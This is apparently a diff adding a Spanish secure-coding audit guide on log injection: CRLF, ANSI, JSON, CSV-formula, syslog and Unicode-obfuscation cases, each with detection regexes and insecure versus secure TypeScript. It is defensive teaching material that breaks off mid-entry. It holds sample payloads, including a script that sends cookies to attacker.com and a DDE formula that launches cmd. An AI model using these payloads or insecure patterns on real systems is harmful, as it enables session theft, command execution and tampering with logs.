@@ -1,0 +1,659 @@
+﻿Investigaciones de Gobernanza Técnica — Lote 08: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+Este documento detalla la especificación técnica de auditoría bajo la norma RULE-0001 para el Dominio 8 (Auditoría, Registro y Gestión de Excepciones Operacionales), enfocándose exclusivamente en el Subdominio 8.1 (Inyección de Registros / Log Injection para Ofuscación de Actividades Maliciosas). Abarca los puntos de control PA-08-01-1401 al PA-08-01-1420.
+PA-08-01-1401 (AUDIT-LOG-INJ-0001) — Inyección CRLF en Cadenas de Registro de Auditoría (Basic Line Forgery)
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+La inyección de Retorno de Carro (\r, %0D) y Salto de Línea (\n, %0A) ocurre cuando datos de entrada de usuario no saneados son concatenados directamente en registros de texto plano. Un atacante puede insertar estos caracteres de control de secuencia de fin de línea para forzar la creación de nuevos registros ficticios en el archivo físico. Esto permite falsificar transacciones, ocultar alertas críticas o fabricar registros de "autenticación exitosa" para desorientar los análisis forenses tras un compromiso de red.
+2. Puntos Clave de Verificación (Checklist)
+Verificar que toda entrada externa sea saneada de caracteres de control de nueva línea (\r, \n) antes de pasar al motor del logger.
+Comprobar que los adaptadores de almacenamiento de archivos de logs apliquen de manera obligatoria transformaciones de codificación.
+Evitar la concatenación cruda de cadenas procedentes de parámetros de peticiones (req.query, req.body, req.headers).
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Detectar la ausencia de sanitización de variables pasadas a los métodos del transcriptor del logger (ej. logger.info, logger.warn).
+Regex Fallback: /\.(info|warn|error|log)\(.*?(req\.(query|body|params|headers|url)).*?\)/g (Si se registra directamente la propiedad del objeto de petición HTTP).
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript / Winston):
+TypeScript
+import winston from 'winston';
+const logger = winston.createLogger({ /* ... */ });
+app.post('/login', (req, res) => {
+  const username = req.body.username;
+  // MAL: Concatenación directa expuesta a CRLF log forgery.
+  logger.info(`Intento de login fallido para el usuario: ${username}`);
+  res.status(401).send('Unauthorized');
+});
+Código Seguro (TypeScript / Winston):
+TypeScript
+import winston from 'winston';
+const logger = winston.createLogger({ /* ... */ });
+function sanitizeCRLF(input: string): string {
+  return input.replace(/[\r\n]/g, '_');
+}
+app.post('/login', (req, res) => {
+  const username = String(req.body.username || '');
+  const cleanUsername = sanitizeCRLF(username);
+  // BIEN: Entrada saneada eliminando secuencias de control de fin de línea
+  logger.info(`Intento de login fallido para el usuario: ${cleanUsername}`);
+  res.status(401).send('Unauthorized');
+});
+PA-08-01-1402 (AUDIT-LOG-INJ-0002) — Inyección de Secuencias de Escape ANSI (Terminal Hijacking & Log Manipulation)
+Severidad: MEDIO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Las secuencias de escape ANSI (como \x1b[ o \u001b[) controlan los colores de salida, el formateo del texto y el movimiento del cursor en terminales UNIX. Si una variable provista por el usuario que contiene códigos ANSI se escribe directamente en la salida estándar (stdout/stderr), un atacante puede alterar los colores del visualizador de logs de la consola, ocultar líneas de registro precedentes mediante comandos de "borrado de línea" (\x1b[2K), o emular resultados de comandos internos para engañar a los administradores de sistemas.
+2. Puntos Clave de Verificación (Checklist)
+Excluir el rango de bytes de control ANSI (0x00-0x1F y 0x7F-0x9F) de las variables mapeadas para almacenamiento en texto plano.
+Sanitizar la entrada de datos antes de enviarla a los transportes de terminal que interpreten comandos de consola.
+3. Patrón de Validación Automatizable (AST / Regex)
+Regex Fallback: /[\u001b\x1b]\[[0-9;]*[a-zA-Z]/g (Inspección en middlewares de sanitización o filtros locales).
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.get('/search', (req, res) => {
+  const query = req.query.q;
+  // MAL: Se imprime un valor crudo que puede contener secuencias ANSI como \x1b[2J (borrar pantalla).
+  console.log(`Search query executed: ${query}`); 
+  res.json({ ok: true });
+});
+Código Seguro (TypeScript):
+TypeScript
+function stripANSI(input: string): string {
+  // Expresión regular estándar para eliminar todas las secuencias de escape ANSI
+  const ansiPattern = /[\u001b\x1b]\[[0-9;]*[a-zA-Z]/g;
+  return input.replace(ansiPattern, '');
+}
+app.get('/search', (req, res) => {
+  const query = String(req.query.q || '');
+  const cleanQuery = stripANSI(query);
+  // BIEN: Salida depurada de comandos de terminal
+  console.log(`Search query executed: ${cleanQuery}`);
+  res.json({ ok: true });
+});
+PA-08-01-1403 (AUDIT-LOG-INJ-0003) — Omisión de Sanitización CRLF en Formateadores Personalizados de Winston/Pino
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Los desarrolladores asumen con frecuencia que los frameworks de registro estructurado como Winston o Pino previenen inherentemente la inyección de líneas. Sin embargo, si se utiliza un formateador de texto personalizado (format.printf de Winston) de manera laxa para construir una salida plana legible, la estructura JSON interna del motor se descarta y las variables vuelven a concatenarse de forma insegura, exponiendo nuevamente el sistema a CRLF Log Forgery.
+2. Puntos Clave de Verificación (Checklist)
+Comprobar que todos los formateadores de salida personalizados (format.printf) incorporen una limpieza explícita de caracteres de salto de línea para cada parámetro interpolado.
+Favorecer formatos nativos estructurados en JSON en entornos de producción.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Localizar definiciones de Winston format.printf y verificar si mapean variables dinámicas directamente sin envolverlas en sanitizadores de cadena o funciones de codificación segura.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript / Winston Custom Formatter):
+TypeScript
+import { createLogger, format, transports } from 'winston';
+const myFormat = format.printf(({ level, message, timestamp }) => {
+  // MAL: 'message' se interpola sin sanitizar. Si contiene CRLF, se rompe el formato estructurado de salida.
+  return `${timestamp} [${level}]: ${message}`;
+});
+const logger = createLogger({
+  format: format.combine(format.timestamp(), myFormat),
+  transports: [new transports.Console()]
+});
+Código Seguro (TypeScript / Winston Custom Formatter):
+TypeScript
+import { createLogger, format, transports } from 'winston';
+const myFormat = format.printf(({ level, message, timestamp }) => {
+  // BIEN: Reemplazo explícito de CRLF en el formateador de salida final
+  const cleanMessage = String(message).replace(/[\r\n]/g, ' ');
+  return `${timestamp} [${level}]: ${cleanMessage}`;
+});
+const logger = createLogger({
+  format: format.combine(format.timestamp(), myFormat),
+  transports: [new transports.Console()]
+});
+PA-08-01-1404 (AUDIT-LOG-INJ-0004) — Inyección de Código Scripting Cruzado en Visores de Logs Basados en Web (Log-Based XSS)
+Severidad: CRÍTICO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Ocurre cuando los registros almacenados que contienen payloads maliciosos de JavaScript o HTML son renderizados en consolas administrativas web de monitoreo (ej. paneles personalizados o dashboards corporativos sin sanitizar). Si el visor interpreta la entrada cruda como HTML en lugar de texto plano codificado, un atacante puede ejecutar código arbitrario con los privilegios de la sesión del administrador que inspecciona el registro.
+2. Puntos Clave de Verificación (Checklist)
+Aplicar codificación de entidades HTML (HTML Entity Encoding) a toda variable del usuario que se almacene o visualice en entornos web.
+Verificar que el visor de logs implemente una política de seguridad de contenido (CSP) restrictiva.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Localizar la escritura de trazas de error u objetos de entrada completos dentro del flujo de persistencia que alimente los visualizadores frontend del sistema.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.post('/feedback', (req, res) => {
+  const feedback = req.body.text; // Ej: "<script>fetch('http://attacker.com/steal?cookie='+document.cookie)</script>"
+  // MAL: Se almacena texto con formato de script directo en la base de datos de auditoría
+  auditLogger.info(`New feedback received: ${feedback}`);
+  res.status(200).send('Submitted');
+});
+Código Seguro (TypeScript):
+TypeScript
+import he from 'he'; // Librería de codificación HTML estricta
+app.post('/feedback', (req, res) => {
+  const rawFeedback = String(req.body.text || '');
+  // BIEN: Codificación de caracteres HTML (<, >, &, ", ') para prevenir inyecciones
+  const secureFeedback = he.encode(rawFeedback);
+  auditLogger.info(`New feedback received: ${secureFeedback}`);
+  res.status(200).send('Submitted');
+});
+PA-08-01-1405 (AUDIT-LOG-INJ-0005) — Inyección de Propiedades Dinámicas en Registros Estructurados JSON (JSON Log Forgery)
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Al registrar logs estructurados en JSON (usando Pino u homólogos), los desarrolladores suelen recurrir al esparcimiento de objetos de entrada utilizando el operador spread (...req.body). Si un atacante inyecta propiedades clave-valor duplicadas que simulen metadatos propios de la infraestructura de registro (ej. "level": "fatal", "timestamp": "2026-01-01"), el motor de logs o el SIEM procesará el objeto JSON y dará preferencia a la última propiedad de la serie, permitiendo alterar la gravedad y el contexto temporal de los registros.
+2. Puntos Clave de Verificación (Checklist)
+Prohibir la expansión directa (...) de objetos del lado del cliente dentro de la carga útil del logger.
+Forzar el mapeo explícito de propiedades individuales fuertemente tipadas.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Detectar nodos de tipo SpreadElement aplicados a objetos de peticiones HTTP en argumentos de invocación del logger.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript / Pino):
+TypeScript
+import pino from 'pino';
+const logger = pino();
+app.post('/update-profile', (req, res) => {
+  // MAL: Un atacante puede enviar { "email": "a@b.com", "level": "fatal", "userId": "root" }
+  // alterando el esquema y las propiedades estructurales del log del SIEM
+  logger.info({ ...req.body }, 'Profile update attempt');
+  res.send('Updated');
+});
+Código Seguro (TypeScript / Pino):
+TypeScript
+import pino from 'pino';
+const logger = pino();
+app.post('/update-profile', (req, res) => {
+  const { email, displayName } = req.body;
+  // BIEN: Mapeo de propiedades explícito y controlado
+  logger.info({
+    profileData: {
+      email: String(email || ''),
+      displayName: String(displayName || '')
+    }
+  }, 'Profile update attempt');
+  res.send('Updated');
+});
+PA-08-01-1406 (AUDIT-LOG-INJ-0006) — Inyección de Fórmulas CSV en Exportadores de Registros de Auditoría (CSV Injection / Formula Injection)
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Las herramientas SIEM o los paneles de administración con frecuencia exponen la capacidad de exportar logs de auditoría a formato CSV. Si los campos del registro (ej. correos de usuarios registrados, descripciones de error) comienzan con caracteres especiales como =, +, -, o @, un atacante puede inyectar fórmulas de hojas de cálculo. Cuando un analista abre el archivo exportado en Excel o Google Sheets, el software ejecutará la fórmula maliciosa de manera automática, pudiendo realizar llamadas remotas (ej. =DDE("cmd";"/C calc";"__DUMMY__")) o exfiltrar datos locales.
+2. Puntos Clave de Verificación (Checklist)
+Asegurar que el sistema exportador valide que ningún campo comience con caracteres de control de fórmulas (=, +, -, @, \t, \r).
+Sanitizar o agregar caracteres de escape (como comillas simples protectoras ') al inicio de los campos sospechosos.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Analizar archivos de exportación de datos CSV e identificar si hay sanitización condicional de caracteres al inicio de cada celda.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript / CSV Generator):
+TypeScript
+import { createWriteStream } from 'fs';
+function exportAuditLogs(logs: any[]) {
+  const stream = createWriteStream('audit_export.csv');
+  logs.forEach(log => {
+    // MAL: Si log.userEmail es "=SUM(1+1)", se escribe directamente, resultando en CSV injection.
+    stream.write(`${log.timestamp},${log.userEmail},${log.action}\n`);
+  });
+}
+Código Seguro (TypeScript / CSV Generator):
+TypeScript
+import { createWriteStream } from 'fs';
+function escapeCSVField(field: string): string {
+  const clean = String(field || '');
+  // BIEN: Si el campo comienza con caracteres de fórmula, se fuerza el escape con comilla simple inicial
+  if (/^[=\+\-\@\t\r]/.test(clean)) {
+    return `'${clean}`;
+  }
+  return clean;
+}
+function exportAuditLogsSecure(logs: any[]) {
+  const stream = createWriteStream('audit_export.csv');
+  logs.forEach(log => {
+    const timestamp = escapeCSVField(log.timestamp);
+    const email = escapeCSVField(log.userEmail);
+    const action = escapeCSVField(log.action);
+    stream.write(`${timestamp},${email},${action}\n`);
+  });
+}
+PA-08-01-1407 (AUDIT-LOG-INJ-0007) — Vulnerabilidades de Cadenas de Formato en Motores de Registro (Format String Vulnerabilities in Logging APIs)
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+El paso de cadenas dinámicas del usuario de forma directa al primer argumento de un transcriptor que use especificaciones de formato estilo printf de C (ej. util.format de Node.js o algunos middlewares de depuración) puede causar que el motor de interpretación busque marcadores (como %s, %j, %d). Si el atacante introduce múltiples %j o %d, puede desencadenar la lectura de variables internas no deseadas del contexto local, fugas de memoria o fallos fatales en el runtime de ejecución (DoS).
+2. Puntos Clave de Verificación (Checklist)
+Forzar el uso de texto estático y plano como primer argumento de cualquier función de registro.
+Proveer parámetros dinámicos exclusivamente de manera explícita y separada del formato estructural.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Analizar que las invocaciones a logger.info(), logger.error(), etc., utilicen únicamente constantes literales de cadena (Literal, TemplateLiteral sin expresiones) en su primer parámetro posicional.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.get('/debug', (req, res) => {
+  const input = req.query.msg;
+  // MAL: Entrada directa en el primer parámetro del logger. Si 'input' es "%j%j%j", romperá el formateador.
+  console.log(String(input)); 
+  res.send('Logged');
+});
+Código Seguro (TypeScript):
+TypeScript
+app.get('/debug', (req, res) => {
+  const input = String(req.query.msg || '');
+  // BIEN: El primer argumento es una plantilla estática literal y el dato se pasa como variable posicional limpia
+  console.log('Mensaje de depuración: %s', input);
+  res.send('Logged');
+});
+PA-08-01-1408 (AUDIT-LOG-INJ-0008) — Alteración Dinámica y No Autorizada del Nivel de Log (Dynamic Log Level Hijacking)
+Severidad: MEDIO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Determinados sistemas exponen rutas de autogestión de endpoints para cambiar el nivel de registro sobre la marcha (de error a debug). Si un atacante logra manipular este estado dynamicamente a través de cabeceras de peticiones sin autenticación o validación en lista blanca (por ejemplo, enviando X-Log-Level: error), puede desactivar el rastreo de eventos críticos en su flujo de peticiones, impidiendo que el sistema registre los intentos de ataque posteriores.
+2. Puntos Clave de Verificación (Checklist)
+Impedir que cabeceras HTTP de peticiones de clientes alteren de forma desatendida el nivel del logger de la aplicación.
+Proteger mediante políticas estrictas de control de accesos (RBAC/Admin-only) los micro-servicios de configuración operativa.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Rastrear sentencias de mutación de niveles de logs (como logger.level = ... o logger.setLevel(...)) acopladas sintácticamente a valores provenientes del contexto de red de peticiones.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.use((req, res, next) => {
+  const reqLogLevel = req.headers['x-log-level'];
+  if (reqLogLevel) {
+    // MAL: Se permite cambiar el nivel global del logger a cualquier cliente externo.
+    logger.level = String(reqLogLevel); 
+  }
+  next();
+});
+Código Seguro (TypeScript):
+TypeScript
+const ALLOWED_LOG_LEVELS = new Set(['info', 'warn', 'error']);
+app.use((req, res, next) => {
+  const reqLogLevel = req.headers['x-log-level'];
+  // BIEN: Validación de rol de administración e inspección estricta contra lista blanca
+  if (reqLogLevel && req.user?.role === 'ADMIN') {
+    const targetLevel = String(reqLogLevel).toLowerCase();
+    if (ALLOWED_LOG_LEVELS.has(targetLevel)) {
+      logger.level = targetLevel;
+    }
+  }
+  next();
+});
+PA-08-01-1409 (AUDIT-LOG-INJ-0009) — Inyección de Delimitadores en Formato de Par Clave-Valor (Splunk/KQL Injection)
+Severidad: MEDIO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Muchos pipelines de procesamiento de registros consolidan logs utilizando pares clave-valor crudos (ej. user=admin action=login status=success). Si los valores no son saneados ni envueltos de manera inmutable, un atacante puede insertar espacios o signos de igualdad (=) para agregar variables ficticias adicionales (ej. user=guest action=login status=fail injected_key=value), evadiendo filtros lógicos o alterando las métricas e indexaciones del motor SIEM.
+2. Puntos Clave de Verificación (Checklist)
+Encerrar entre comillas dobles protectores ("...") todo valor dinámico en formatos clave-valor.
+Eliminar o escapar comillas internas presentes en los datos del usuario.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Verificar la presencia de concatenaciones directas del tipo clave=${valor} sin la presencia de escapes o envoltorios protectores adecuados.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+function logKeyValue(user: string, action: string) {
+  // MAL: Si user es 'jhon action=admin', el registro resultante será 'user=jhon action=admin action=write'
+  logger.info(`user=${user} action=${action}`);
+}
+Código Seguro (TypeScript):
+TypeScript
+function cleanValue(val: string): string {
+  // Remueve comillas dobles y escapa caracteres de control para mantener la integridad del par
+  return val.replace(/"/g, '\\"').replace(/[\r\n]/g, ' ');
+}
+function logKeyValueSecure(user: string, action: string) {
+  const safeUser = cleanValue(user);
+  const safeAction = cleanValue(action);
+  // BIEN: Envuelto en comillas estables para evitar que el motor interprete parámetros inyectados
+  logger.info(`user="${safeUser}" action="${safeAction}"`);
+}
+PA-08-01-1410 (AUDIT-LOG-INJ-0010) — Inundación de Logs de Auditoría para Denegación de Servicio (Log Flooding DoS)
+Severidad: MEDIO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Un endpoint expuesto que registre payloads, trazas de errores complejas o volcados de datos completos sin restricción de tamaño, permite a los atacantes enviar peticiones maliciosas masivas (ej. strings gigantescos de cientos de MB en inputs del usuario). Esto satura la capacidad del búfer de persistencia y llena el disco de almacenamiento físico (Out of Disk space), forzando el colapso del sistema de registro y de la aplicación completa.
+2. Puntos Clave de Verificación (Checklist)
+Limitar el tamaño máximo de los strings o payloads que son enviados de forma directa al transcriptor de logs.
+Asegurar el uso de middlewares de descarte y control de límites de carga (Rate Limiting y Max Request Body Size).
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Buscar registros de variables externas que provengan de fuentes no tipadas o desprovistas de límites lógicos.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.post('/api/report-error', (req, res) => {
+  // MAL: Registro directo de una propiedad masiva de entrada del cliente sin validación de longitud
+  logger.error(`Error report received: ${req.body.stackTrace}`);
+  res.status(200).send('Reported');
+});
+Código Seguro (TypeScript):
+TypeScript
+app.post('/api/report-error', (req, res) => {
+  const rawStackTrace = String(req.body.stackTrace || '');
+  // BIEN: Truncar el string de entrada a un tamaño máximo razonable para mitigar agotamiento de disco
+  const truncatedStackTrace = rawStackTrace.slice(0, 1000);
+  logger.error(`Error report received: ${truncatedStackTrace}`);
+  res.status(200).send('Reported');
+});
+PA-08-01-1411 (AUDIT-LOG-INJ-0011) — Inyección de Cabeceras en Protocolo Syslog (Syslog RFC5424 / RFC3164 Vulnerability)
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Al enviar trazas de logs de red a concentradores centrales utilizando implementaciones directas de transporte Syslog (RFC5424 o RFC3164), se requiere el formateo correcto de metadatos como el PRI, Hostname, APP-NAME, o MSGID. Si se permite que variables del usuario manipulen estos campos sin validación estricta, el atacante puede alterar la clasificación de gravedad de la alerta o simular que el log se originó en una dirección IP, host u origen de red diferente y confiable.
+2. Puntos Clave de Verificación (Checklist)
+Validar que los campos que rellenan el encabezado de Syslog cumplan las restricciones de la RFC (ej. caracteres alfanuméricos limitados, longitud máxima estricta).
+Prohibir la alteración dinámica de la dirección del host emisor mediante cabeceras de peticiones del cliente.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Localizar instanciaciones o flujos de transporte Syslog donde propiedades estructurales del paquete de red se asistan de variables de entrada directas del cliente.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+import syslog from 'modern-syslog';
+app.post('/syslog-emit', (req, res) => {
+  const clientAppName = req.body.appName; 
+  // MAL: Se inyecta directamente un APP-NAME manipulable que puede contener espacios o corchetes,
+  // rompiendo la cabecera e interpretador del daemon Syslog remoto.
+  syslog.log(syslog.level.LOG_INFO, `MSG: action completed`, clientAppName);
+  res.send('Done');
+});
+Código Seguro (TypeScript):
+TypeScript
+import syslog from 'modern-syslog';
+app.post('/syslog-emit', (req, res) => {
+  const rawAppName = String(req.body.appName || '');
+  // BIEN: Exigir patrón estrictamente alfanumérico y límite de longitud estricto (RFC5424)
+  const safeAppName = rawAppName.replace(/[^a-zA-Z0-9]/g, '').slice(0, 48);
+  const finalAppName = safeAppName || 'DefaultApp';
+  syslog.log(syslog.level.LOG_INFO, `MSG: action completed`, finalAppName);
+  res.send('Done');
+});
+PA-08-01-1412 (AUDIT-LOG-INJ-0012) — Inyección de Ofuscación para Evadir Alertas de SIEM (SIEM Alert Bypassing via Forged Logs)
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Un atacante puede intentar evadir reglas de monitorización del SIEM inyectando sub-strings que anulen las expresiones regulares de alertas de seguridad del SOC. Por ejemplo, si el SIEM genera alarmas ante el patrón authentication failed for admin, el atacante puede inyectar bytes de retroceso (\b), caracteres invisibles de unión de ancho cero (ZWJ) o alternar secuencias de comandos para que el log se almacene de forma literal pero con caracteres intercalados, impidiendo que el motor de regex del SIEM detecte la intrusión.
+2. Puntos Clave de Verificación (Checklist)
+Aplicar normalización y purgado exhaustivo de caracteres Unicode especiales y bytes no imprimibles antes del proceso de almacenamiento.
+Implementar firmas y hashes de coherencia en campos clave de los eventos del negocio.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Escanear la ausencia de desinfección de rangos extendidos Unicode y caracteres invisibles en componentes de sanitización de logs.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.post('/admin/access', (req, res) => {
+  const username = req.body.username; // Ej: "a\u200Bd\u200Bm\u200Bi\u200Bn"
+  // MAL: Se registra el valor con caracteres de unión invisibles.
+  // El SIEM no disparará la alarma "access denied to admin" porque la palabra contiene espacios de ancho cero.
+  logger.warn(`Access denied to user: ${username}`);
+  res.status(403).send('Forbidden');
+});
+Código Seguro (TypeScript):
+TypeScript
+app.post('/admin/access', (req, res) => {
+  const rawUsername = String(req.body.username || '');
+  // BIEN: Sanitización eliminando caracteres invisibles Unicode, espacios de ancho cero (ZWSP)
+  // y normalización estricta.
+  const cleanUsername = rawUsername
+    .normalize('NFKC')
+    .replace(/[\u200B-\u200D\uFEFF]/g, '')
+    .replace(/[^\x20-\x7E]/g, ''); // Deja solo caracteres ASCII imprimibles
+  logger.warn(`Access denied to user: ${cleanUsername}`);
+  res.status(403).send('Forbidden');
+});
+PA-08-01-1413 (AUDIT-LOG-INJ-0013) — Inyección de Byte Nulo en Canales de Registros (Null-Byte Log Stream Termination)
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+El carácter de terminación de cadena byte nulo (\x00 o %00) inyectado en un flujo de logs. En sistemas de análisis de logs escritos en C/C++ u otros motores que gestionen strings nativos con buffers terminados en nulo, la presencia de un \x00 interrumpe de forma prematura la lectura de la línea física del archivo, ocultando por completo cualquier mensaje o metadato crítico de seguridad que se escriba de manera contigua después del byte nulo.
+2. Puntos Clave de Verificación (Checklist)
+Saneamiento explícito de caracteres de byte nulo (\x00, \0, \u0000) en toda variable externa procesada por el logger.
+Comprobar que el serializador de strings del sistema filtre secuencias de escape nulas en buffers antes de su persistencia.
+3. Patrón de Validación Automatizable (AST / Regex)
+Regex Fallback: /\x00|\\x00|\\0/g (Manejo dentro de filtros globales de datos).
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.get('/api/log', (req, res) => {
+  const userPayload = req.query.data; // Ej: "authenticated_user\x00_malicious_command"
+  // MAL: Se asume que el backend gestionará toda la cadena. Si el SIEM lee en C, el log se cortará en "authenticated_user".
+  logger.info(`Received data: ${userPayload}`);
+  res.send('Logged');
+});
+Código Seguro (TypeScript):
+TypeScript
+app.get('/api/log', (req, res) => {
+  const rawPayload = String(req.query.data || '');
+  // BIEN: Reemplazo explícito y eliminación de bytes nulos del stream
+  const cleanPayload = rawPayload.replace(/\x00/g, '[NULL]');
+  logger.info(`Received data: ${cleanPayload}`);
+  res.send('Logged');
+});
+PA-08-01-1414 (AUDIT-LOG-INJ-0014) — Exfiltración de Datos Enmascarada en Logs de Depuración (Data Exfiltration via Debug Log Leakage)
+Severidad: CRÍTICO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+La exposición indiscriminada de variables globales o volcados de memoria en los flujos de registro del sistema. Un atacante puede explotar fallas de asignación interna para forzar que la aplicación registre buffers completos en los archivos de traza (por ejemplo, respuestas descifradas, claves temporales de sesión). De este modo, los canales de logging del sistema se convierten en una autopista de exfiltración inadvertida para terceros.
+2. Puntos Clave de Verificación (Checklist)
+Prohibir el registro crudo de buffers (Buffer), objetos completos de peticiones de red o memoria cruda.
+Mapear y registrar únicamente tipos de datos primitivos (string, number, boolean) previamente validados y sanitizados.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Detectar llamadas del logger que pasen como argumento de objeto completo referencias directas a objetos de buffer o variables de respuesta en runtime sin desestructurar.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.post('/api/crypto-process', (req, res) => {
+  const secureBuffer = crypto.randomBytes(32);
+  // MAL: Se registra el buffer completo directamente en logs de auditoría.
+  logger.debug({ payload: secureBuffer }, 'Cryptography initialized'); 
+  res.send('Initialized');
+});
+Código Seguro (TypeScript):
+TypeScript
+app.post('/api/crypto-process', (req, res) => {
+  const secureBuffer = crypto.randomBytes(32);
+  // BIEN: Solo se registra la inicialización como evento semántico, omitiendo el material criptográfico sensible.
+  logger.debug({ 
+    event: 'CRYPTO_INIT',
+    initializedSuccess: true
+  }, 'Cryptography initialized');
+  res.send('Initialized');
+});
+PA-08-01-1415 (AUDIT-LOG-INJ-0015) — Ofuscación de Logs Mediante Homóglifos Unicode y Caracteres Invisibles
+Severidad: MEDIO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+El uso de caracteres homóglifos (caracteres de alfabetos alternativos visualmente idénticos a los del abecedario latino, como la 'а' cirílica \u0430) permite camuflar identidades y comandos dentro de las trazas de auditoría. Un atacante puede registrar usuarios o recursos cuyos nombres simulen ser cuentas legítimas (ej. аdmin), forzando a que las investigaciones de seguridad se dirijan a recursos incorrectos o permitiendo el bypass de alertas automatizadas.
+2. Puntos Clave de Verificación (Checklist)
+Forzar la normalización de cadenas mediante normalizaciones de compatibilidad Unicode (String.prototype.normalize('NFKC')).
+Bloquear o advertir caracteres no ASCII en nombres de usuario y parámetros que se envíen a los logs de auditoría esenciales.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Verificar la presencia del método .normalize() al procesar variables que representen nombres o recursos críticos antes de escribirlos en logs.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+app.post('/register', (req, res) => {
+  const username = req.body.username; // Ej: "аdmin" (con 'a' cirílica \u0430)
+  // MAL: Se registra el string de forma directa, permitiendo suplantación visual en logs forenses.
+  logger.info(`New user registered: ${username}`);
+  res.send('Success');
+});
+Código Seguro (TypeScript):
+TypeScript
+app.post('/register', (req, res) => {
+  const rawUsername = String(req.body.username || '');
+  // BIEN: Normalización estricta y validación contra juego de caracteres ASCII imprimibles
+  const normalized = rawUsername.normalize('NFKC');
+  const cleanUsername = normalized.replace(/[^\x20-\x7E]/g, '[UNC_CHAR]');
+  logger.info(`New user registered: ${cleanUsername}`);
+  res.send('Success');
+});
+PA-08-01-1416 (AUDIT-LOG-INJ-0016) — Inyección XML/XPath en Motores de Registro Basados en Esquemas Corporativos
+Severidad: ALTO
+Dominio Relacionado: Dominio 8: Auditoría, Registro (Logging) y Gestión de Excepciones Operacionales
+1. Contexto y Detalle Técnico
+Cuando los sistemas de visualización de logs o servidores de recolección intermedios gestionan y estructuran la entrada de trazas utilizando XML (ej. configuraciones antiguas de Log4js o transporte corporativo basado en esquemas). Si las entradas del usuario se registran sin conversión previa, el atacante puede inyectar etiquetas XML maliciosas que desborden los parsers aguas abajo o inyectar directivas de configuración XML que re-encaminen las salidas físicas de registros.
+2. Puntos Clave de Verificación (Checklist)
+Validar y escapar los metacaracteres reservados XML (<, >, &, ", ') en toda entrada antes de procesarla en transportes de registro XML estructurados.
+3. Patrón de Validación Automatizable (AST / Regex)
+Lógica de Detección: Comprobar la existencia de filtros XML en transportes de registro definidos con formatos nativos XML.
+4. Plantilla de Mitigación y Corrección
+Código Inseguro (TypeScript):
+TypeScript
+function logXmlMessage(userId: string, data: string) {
+  // MAL: Concatenación directa de cadenas que expone la estructura XML a inyección de nodos
